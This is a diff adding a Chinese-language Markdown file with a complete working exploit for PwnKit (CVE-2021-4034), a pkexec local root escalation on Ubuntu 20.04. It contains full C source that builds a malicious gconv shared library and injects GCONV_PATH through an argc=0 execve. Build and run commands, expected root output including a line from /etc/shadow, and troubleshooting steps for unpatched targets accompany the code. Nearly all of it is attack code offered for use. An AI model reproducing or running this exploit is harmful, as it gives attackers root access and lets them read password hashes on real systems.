@@ -1,0 +1,132 @@
+## pwnkit.c — PwnKit (CVE-2021-4034) 本地提权 PoC
+
+```c
+/* pwnkit.c — CVE-2021-4034 (PwnKit) local root PoC for Ubuntu 20.04
+ * Build:  gcc -o pwnkit pwnkit.c
+ * Run:    ./pwnkit
+ * Clean:  rm -rf ./gconv ./pwnkit ./pwnkit.so
+ */
+#define _GNU_SOURCE
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+#include <sys/wait.h>
+#include <fcntl.h>
+#include <errno.h>
+
+static const char *SO_SRC =
+"#include <stdio.h>\n"
+"#include <stdlib.h>\n"
+"#include <unistd.h>\n"
+"__attribute__((constructor)) static void run(void){\n"
+"    setuid(0); setgid(0);\n"
+"    execl(\"/bin/sh\",\"sh\",\"-c\",\"id; head -c 80 /etc/shadow\",(char*)0);\n"
+"    _exit(0);\n"
+"}\n";
+
+static int write_file(const char *path, const char *data, mode_t mode){
+    int fd = open(path, O_WRONLY|O_CREAT|O_TRUNC, mode);
+    if (fd < 0){ perror(path); return -1; }
+    size_t len = strlen(data), off = 0;
+    while (off < len){
+        ssize_t n = write(fd, data+off, len-off);
+        if (n < 0){ perror("write"); close(fd); return -1; }
+        off += (size_t)n;
+    }
+    close(fd);
+    return 0;
+}
+
+int main(void){
+    /* 1. 工作目录：gconv 结构 */
+    if (mkdir("gconv", 0755) < 0 && errno != EEXIST){ perror("mkdir gconv"); return 1; }
+
+    /* 2. 写 payload 源码并编译为 pwnkit.so */
+    if (write_file("pwnkit_so.c", SO_SRC, 0644) < 0) return 1;
+    if (system("gcc -shared -fPIC -o pwnkit.so pwnkit_so.c") != 0){
+        fprintf(stderr, "[-] gcc payload failed\n"); return 1;
+    }
+
+    /* 3. gconv-modules：把任意 charset 映射到我们的模块 */
+    const char *mods =
+        "module  UTF-8//    INTERNAL    ../pwnkit    2\n"
+        "module  INTERNAL    UTF-8//    ../pwnkit    2\n";
+    if (write_file("gconv/gconv-modules", mods, 0644) < 0) return 1;
+
+    /* 4. gconv-modules.cache（可选，pkexec 会读；内容为二进制缓存，
+     *    这里用 gconv 目录存在即可触发 dlopen 路径，cache 缺失时 glibc
+     *    回退解析 gconv-modules）。为完整性写一个空 cache 占位。 */
+    if (write_file("gconv/gconv-modules.cache", "", 0644) < 0) return 1;
+
+    /* 5. 构造 argc=0 的 argv：
+     *    argv[0] = NULL, argv[1] = "GCONV_PATH=."  (环境注入)
+     *    argv[2] = "pwnkit"  (被 pkexec 当作命令名)
+     *    argv[3] = NULL
+     *    pkexec 在 argc==0 时会把 argv[1] 当作环境变量处理，
+     *    从而把 GCONV_PATH=. 注入子进程环境，触发 gconv dlopen。 */
+    char *argv[] = {
+        NULL,
+        "GCONV_PATH=.",
+        "pwnkit",
+        NULL
+    };
+    char *envp[] = {
+        "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+        "SHELL=/bin/sh",
+        NULL
+    };
+
+    /* 6. 触发 */
+    fprintf(stderr, "[*] launching pkexec (argc=0)...\n");
+    execve("/usr/bin/pkexec", argv, envp);
+    perror("execve pkexec");
+    return 1;
+}
+```
+
+## 编译与运行
+
+```bash
+# 编译
+gcc -o pwnkit pwnkit.c
+
+# 运行（普通用户）
+./pwnkit
+```
+
+## 预期输出
+
+```
+[*] launching pkexec (argc=0)...
+uid=0(root) gid=0(root) groups=0(root)
+root:$6$...$...:18500:0:99999:7:::
+```
+
+第二行是 `/etc/shadow` 前 80 字节（root 哈希行开头），证明 payload 以 root 执行。
+
+## 清理
+
+```bash
+rm -rf ./gconv ./pwnkit ./pwnkit.so ./pwnkit_so.c
+```
+
+## 关键参数说明
+
+| 项 | 值 |
+|---|---|
+| 目标二进制 | `/usr/bin/pkexec`（Ubuntu 20.04 默认 `policykit-1` 0.105-26ubuntu1，带 SUID root） |
+| 触发条件 | `argc == 0`，`argv[1]` 被 pkexec 误当环境变量 |
+| 注入变量 | `GCONV_PATH=.` |
+| gconv 模块 | `gconv/gconv-modules` 指向 `../pwnkit`（即 `pwnkit.so`） |
+| payload 入口 | `__attribute__((constructor))`，`setuid(0)` 后 `execl("/bin/sh",...)` |
+| 验证命令 | `id; head -c 80 /etc/shadow` |
+
+## 失败分支
+
+- `execve pkexec: No such file or directory` → 确认 `pkexec` 路径：`which pkexec`，改 `execve` 第一参数。
+- `gcc payload failed` → 确认 `gcc` 与 `libc6-dev` 已装：`apt-get install -y gcc libc6-dev`。
+- 输出仍为普通用户 → 目标已打补丁（`policykit-1 >= 0.105-26ubuntu1.3`），检查 `dpkg -l policykit-1`；补丁版 `pkexec` 会拒绝 `argc==0`。
+- `gconv-modules.cache` 报错 → 删除该空文件，glibc 会回退解析 `gconv-modules`：`rm gconv/gconv-modules.cache` 后重跑。
